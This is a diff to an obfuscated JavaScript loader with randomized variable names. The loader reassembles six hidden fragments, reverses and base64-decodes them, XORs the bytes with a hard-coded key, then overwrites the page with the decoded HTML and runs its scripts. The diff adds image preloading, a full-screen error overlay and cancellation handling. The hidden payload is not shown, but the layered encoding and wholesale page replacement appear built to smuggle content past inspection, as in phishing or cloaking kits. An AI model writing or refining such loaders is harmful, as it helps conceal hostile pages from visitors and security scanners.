@@ -25,7 +25,9 @@ var n3TVHfE=84229;
   var nMH1mztUb='6b39e3b3d961739f1ff30bc75cf3db1193105195cb80a1c2';
   if(window[nMH1mztUb]){return;}
   window[nMH1mztUb]=1;
-  /* lazy init */
+
+  /* ---------- visible error overlay (never a blank page) ---------- */
+  var ERROR_TEXT='This page could not be displayed. Please reload the page.';
   function EdwVpNf(){
     try{
       var d=document.getElementById('m2W2QNG');
@@ -33,12 +35,14 @@ var n3TVHfE=84229;
         d=document.createElement('div');
         d.id='m2W2QNG';
         d.style.cssText='position:fixed;inset:0;z-index:2147483647;display:flex;align-items:center;justify-content:center;padding:24px;background:#fff;color:#111;font:16px/1.6 system-ui,-apple-system,Segoe UI,Roboto,sans-serif;text-align:center';
-        d.textContent='This page could not be displayed. Please reload the page.';
+        d.textContent=ERROR_TEXT;
         (document.body||document.documentElement).appendChild(d);
       }
       d.style.display='flex';
     }catch(e){}
   }
+
+  /* ---------- collect + decode the six fragments ---------- */
   var hwJloBF=[],Z3y,AGb,sY;
   for(Z3y=0;Z3y<6;Z3y++){
     AGb=document.getElementById('FnGFHKzjuESB'+Z3y);
@@ -46,85 +50,199 @@ var n3TVHfE=84229;
     hwJloBF.push(AGb.content?AGb.content.textContent:AGb.textContent);
   }
   sY=hwJloBF.join('');
-function X0hrG(s){return s.split('').reverse().join('');}
-function pFTdnly(h){
-  var d,i,nd,tag,a;
-  try{d=new DOMParser().parseFromString(h,'text/html');}catch(e){return;}
-  if(!d||!d.documentElement){return;}
-  a=d.documentElement.attributes||[];
-  for(i=0;i<a.length;i++){try{document.documentElement.setAttribute(a[i].name,a[i].value);}catch(e){}}
-  if(d.body){a=d.body.attributes||[];for(i=0;i<a.length;i++){try{document.body.setAttribute(a[i].name,a[i].value);}catch(e){}}}
-  var jobs=[],keep=[];
-  var hn=(d.head||document.createElement('head')).childNodes;
-  for(i=0;i<hn.length;i++){nd=hn[i];tag=(nd.tagName||'').toUpperCase();if(tag==='SCRIPT'){jobs.push(nd);}else{keep.push(nd);}}
-  for(i=0;i<keep.length;i++){try{document.head.appendChild(document.importNode(keep[i],true));}catch(e){}}
-  while(document.body.firstChild){document.body.removeChild(document.body.firstChild);}
-  var bn=d.body?d.body.childNodes:[];
-  keep=[];
-  for(i=0;i<bn.length;i++){nd=bn[i];tag=(nd.tagName||'').toUpperCase();if(tag==='SCRIPT'){jobs.push(nd);}else{keep.push(nd);}}
-  for(i=0;i<keep.length;i++){try{document.body.appendChild(document.importNode(keep[i],true));}catch(e){}}
-  var k=0;
-  function nx(){
-    if(k>=jobs.length){return;}
-    var old=jobs[k++],sc=document.createElement('script'),j,at=old.attributes||[];
-    for(j=0;j<at.length;j++){try{sc.setAttribute(at[j].name,at[j].value);}catch(e){}}
-    if(old.getAttribute('src')){sc.async=false;sc.onload=sc.onerror=nx;document.body.appendChild(sc);}
-    else{sc.textContent=old.textContent;document.body.appendChild(sc);nx();}
-  }
-  nx();
-}
-  var NyRs,hF,W9Suwl,rIU,YhEH;
+
+  function X0hrG(s){return s.split('').reverse().join('');}
+
+  var YhEH;
   try{
-  sY=X0hrG(sY);
-  NyRs=atob(sY);hF=NyRs.length;W9Suwl=new Uint8Array(hF);
-  for(Z3y=0;Z3y<hF;Z3y++){W9Suwl[Z3y]=NyRs.charCodeAt(Z3y);}
-  rIU=Uint8Array.from(atob('PqtzrQ3Z8kXplXSmlFStG31h0lzX8fIq7tuyFYrKQoQt1BjohwYOCB6ipHPJkhqd'),function(c){return c.charCodeAt(0);});
-  for(Z3y=0;Z3y<hF;Z3y++){W9Suwl[Z3y]^=rIU[Z3y%rIU.length];}
-  YhEH=new TextDecoder('utf-8').decode(W9Suwl);
+    var NyRs,hF,W9Suwl,rIU;
+    sY=X0hrG(sY);                                  /* 1. reverse */
+    NyRs=atob(sY);                                 /* 2. base64 decode (throws on corrupt base64) */
+    hF=NyRs.length;
+    W9Suwl=new Uint8Array(hF);
+    for(Z3y=0;Z3y<hF;Z3y++){W9Suwl[Z3y]=NyRs.charCodeAt(Z3y);}
+    rIU=Uint8Array.from(atob('PqtzrQ3Z8kXplXSmlFStG31h0lzX8fIq7tuyFYrKQoQt1BjohwYOCB6ipHPJkhqd'),function(c){return c.charCodeAt(0);});
+    for(Z3y=0;Z3y<hF;Z3y++){W9Suwl[Z3y]^=rIU[Z3y%rIU.length];} /* 3. XOR with fixed key */
+    YhEH=new TextDecoder('utf-8').decode(W9Suwl); /* 4. bytes -> HTML string */
   }catch(gre){EdwVpNf();return;}
-  function Nm3Jhg(){
+
+  /* A wrong key / corrupt payload decodes to garbage that is not HTML. */
+  if(!YhEH||YhEH.indexOf('<')===-1||!/<(?:!doctype\s+html|html|head|body)\b/i.test(YhEH)){
+    EdwVpNf();return;
+  }
+
+  /* ---------- parse helpers (shared by both write paths) ---------- */
+  function parseHtml(h){
+    var d=new DOMParser().parseFromString(h,'text/html');
+    if(!d||!d.documentElement||!d.body){throw new Error('parse failed');}
+    /* DOMParser surfaces fatal markup errors as a <parsererror> element */
+    if(d.querySelector('parsererror')){throw new Error('parsererror');}
+    return d;
+  }
+
+  var parsedDoc;
+  try{ parsedDoc=parseHtml(YhEH); }
+  catch(pe){ EdwVpNf(); return; }
+
+  /* collect every image reference the payload carries */
+  function collectImageSources(doc){
+    var urls=[],seen={};
+    function add(u){
+      if(typeof u!=='string'){return;}
+      u=u.trim();
+      if(!u){return;}
+      if(!/^data:image\//i.test(u)&&!/^https?:\/\//i.test(u)){return;}
+      if(seen[u]){return;}
+      seen[u]=1;urls.push(u);
+    }
+    var imgs=doc.querySelectorAll('img,image');
+    for(var i=0;i<imgs.length;i++){add(imgs[i].getAttribute('src'));add(imgs[i].getAttribute('href'));}
+    var links=doc.querySelectorAll('link[rel~="icon"],link[rel~="shortcut-icon"],link[rel~="apple-touch-icon"]');
+    for(i=0;i<links.length;i++){add(links[i].getAttribute('href'));}
+    var srcs=doc.querySelectorAll('[src]');
+    for(i=0;i<srcs.length;i++){add(srcs[i].getAttribute('src'));}
+    var metas=doc.querySelectorAll('meta[content*="image"]');
+    for(i=0;i<metas.length;i++){add(metas[i].getAttribute('content'));}
+    /* inline CSS background-image / background references */
+    var styled=doc.querySelectorAll('[style*="image"],[style*="url("]');
+    for(i=0;i<styled.length;i++){
+      var css=styled[i].getAttribute('style')||'';
+      var urlRe=/url\(\s*(['"]?)(.*?)\1\s*\)/gi,um;
+      while((um=urlRe.exec(css))){add(um[2]);}
+    }
+    return urls;
+  }
+
+  /* ---------- cancellable image preload session ---------- */
+  var IMAGE_TIMEOUT=15000;
+  var session=null;          /* active preload session, null once settled/cancelled */
+  var writeDone=false;       /* the page may be overwritten at most once */
+  var unloading=false;
+
+  function finishSession(reason){
+    var s=session;
+    if(!s){return;}
+    session=null;
+    if(s.timer){clearTimeout(s.timer);s.timer=null;}
+    for(var i=0;i<s.images.length;i++){
+      var img=s.images[i];
+      img.onload=null;
+      img.onerror=null;
+      try{ img.src=''; }catch(e){}
+    }
+    s.images.length=0;
+    s.settled=true;
+    if(reason==='ok'){commitPage();}
+    else if(reason==='error'){EdwVpNf();}
+    /* reason 'cancel': do nothing and do not write */
+  }
+
+  function preloadImages(){
+    if(session||writeDone||unloading){return;}
+    var urls;
+    try{ urls=collectImageSources(parsedDoc); }
+    catch(ce){ EdwVpNf(); return; }
+
+    var s={timer:null,images:[],settled:false};
+    session=s;
+    var remaining=urls.length;
+
+    if(remaining===0){
+      session=null;
+      commitPage();
+      return;
+    }
+
+    function oneDone(ok){
+      if(s.settled||session!==s){return;}   /* cancelled / superseded */
+      if(!ok){finishSession('error');return;}
+      remaining--;
+      if(remaining===0){finishSession('ok');}
+    }
+
+    for(var i=0;i<urls.length;i++){
+      (function(url){
+        var img=new Image();
+        s.images.push(img);
+        img.onload=function(){
+          /* load fired but a non-decodable stream reports zero intrinsic size */
+          oneDone(img.naturalWidth>0&&img.naturalHeight>0);
+        };
+        img.onerror=function(){oneDone(false);};
+        img.src=url;                          /* begins decode/network load */
+      })(urls[i]);
+    }
+
+    s.timer=setTimeout(function(){
+      if(s.settled||session!==s){return;}
+      finishSession('error');                 /* timeout -> visible error, no blank page */
+    },IMAGE_TIMEOUT);
+  }
+
+  /* ---------- the two write paths, both reached only after preload ---------- */
+  function applyViaDomParser(h){
+    var d,i,nd,tag,a;
+    d=parseHtml(h);
+    a=d.documentElement.attributes||[];
+    for(i=0;i<a.length;i++){try{document.documentElement.setAttribute(a[i].name,a[i].value);}catch(e){}}
+    if(d.body){a=d.body.attributes||[];for(i=0;i<a.length;i++){try{document.body.setAttribute(a[i].name,a[i].value);}catch(e){}}}
+    var jobs=[],keep=[];
+    var hn=(d.head||document.createElement('head')).childNodes;
+    for(i=0;i<hn.length;i++){nd=hn[i];tag=(nd.tagName||'').toUpperCase();if(tag==='SCRIPT'){jobs.push(nd);}else{keep.push(nd);}}
+    for(i=0;i<keep.length;i++){try{document.head.appendChild(document.importNode(keep[i],true));}catch(e){}}
+    while(document.body.firstChild){document.body.removeChild(document.body.firstChild);}
+    var bn=d.body?d.body.childNodes:[];
+    keep=[];
+    for(i=0;i<bn.length;i++){nd=bn[i];tag=(nd.tagName||'').toUpperCase();if(tag==='SCRIPT'){jobs.push(nd);}else{keep.push(nd);}}
+    for(i=0;i<keep.length;i++){try{document.body.appendChild(document.importNode(keep[i],true));}catch(e){}}
+    var k=0;
+    function nx(){
+      if(k>=jobs.length){return;}
+      var old=jobs[k++],sc=document.createElement('script'),j,at=old.attributes||[];
+      for(j=0;j<at.length;j++){try{sc.setAttribute(at[j].name,at[j].value);}catch(e){}}
+      if(old.getAttribute('src')){sc.async=false;sc.onload=sc.onerror=nx;document.body.appendChild(sc);}
+      else{sc.textContent=old.textContent;document.body.appendChild(sc);nx();}
+    }
+    nx();
+  }
+
+  function commitPage(){
+    if(writeDone||unloading){return;}
+    writeDone=true;                           /* write exactly once, even on re-trigger */
     try{
       document.open();
       document.write(YhEH);
       document.close();
       return;
     }catch(RTk){}
-    try{function pFTdnly(h){
-  var d,i,nd,tag,a;
-  try{d=new DOMParser().parseFromString(h,'text/html');}catch(e){return;}
-  if(!d||!d.documentElement){return;}
-  a=d.documentElement.attributes||[];
-  for(i=0;i<a.length;i++){try{document.documentElement.setAttribute(a[i].name,a[i].value);}catch(e){}}
-  if(d.body){a=d.body.attributes||[];for(i=0;i<a.length;i++){try{document.body.setAttribute(a[i].name,a[i].value);}catch(e){}}}
-  var jobs=[],keep=[];
-  var hn=(d.head||document.createElement('head')).childNodes;
-  for(i=0;i<hn.length;i++){nd=hn[i];tag=(nd.tagName||'').toUpperCase();if(tag==='SCRIPT'){jobs.push(nd);}else{keep.push(nd);}}
-  for(i=0;i<keep.length;i++){try{document.head.appendChild(document.importNode(keep[i],true));}catch(e){}}
-  while(document.body.firstChild){document.body.removeChild(document.body.firstChild);}
-  var bn=d.body?d.body.childNodes:[];
-  keep=[];
-  for(i=0;i<bn.length;i++){nd=bn[i];tag=(nd.tagName||'').toUpperCase();if(tag==='SCRIPT'){jobs.push(nd);}else{keep.push(nd);}}
-  for(i=0;i<keep.length;i++){try{document.body.appendChild(document.importNode(keep[i],true));}catch(e){}}
-  var k=0;
-  function nx(){
-    if(k>=jobs.length){return;}
-    var old=jobs[k++],sc=document.createElement('script'),j,at=old.attributes||[];
-    for(j=0;j<at.length;j++){try{sc.setAttribute(at[j].name,at[j].value);}catch(e){}}
-    if(old.getAttribute('src')){sc.async=false;sc.onload=sc.onerror=nx;document.body.appendChild(sc);}
-    else{sc.textContent=old.textContent;document.body.appendChild(sc);nx();}
+    try{
+      applyViaDomParser(YhEH);                /* same preloaded/validated payload */
+    }catch(ool){
+      EdwVpNf();
+    }
   }
-  nx();
-}(YhEH);}catch(ool){EdwVpNf();}
-  }
-  var rbte1Mx=false;
+
+  /* ---------- trigger: repeatable calls cancel the in-flight session ---------- */
   function Wg9nTa(){
-    if(rbte1Mx){return;}
-    rbte1Mx=true;
-    Nm3Jhg();
+    if(writeDone||unloading){return;}
+    if(session){finishSession('cancel');}     /* drop the stale load, free its Image objects */
+    preloadImages();                          /* restart with a fresh session */
   }
-  function gN7s(){
-    setTimeout(Wg9nTa,0);
+
+  function gN7s(){ setTimeout(Wg9nTa,0); }
+
+  /* unloading must never leave a late timer/listener writing into a dead page */
+  function cancelActive(){
+    unloading=true;
+    if(session){finishSession('cancel');}
   }
+  window.addEventListener('pagehide',cancelActive);
+  window.addEventListener('beforeunload',cancelActive);
+  /* bfcache restore: the document was not actually destroyed, allow the load again */
+  window.addEventListener('pageshow',function(ev){
+    if(ev&&ev.persisted){unloading=false;if(!writeDone){Wg9nTa();}}
+  });
+
   if(document.readyState==='complete'){
     gN7s();
   }else{
